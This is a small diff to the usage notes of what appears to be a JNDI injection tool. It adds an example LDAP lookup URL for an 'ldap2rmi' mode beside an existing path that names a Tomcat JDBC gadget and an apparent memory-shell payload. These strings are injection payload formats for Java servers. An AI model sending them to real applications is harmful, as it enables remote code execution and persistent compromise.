@@ -51,6 +51,12 @@ ldap://127.0.0.1:1389/TomcatJdbc/M-EX-MS-TFMSFromJMX-gz/org.apache.tomcat.dbcp.d
 
 # ldap2rmi
 
+```示例
+ldap://127.0.0.1:1389/ldap2rmi/rmi参数
+```
+
 # onlyref
+
+
 
 
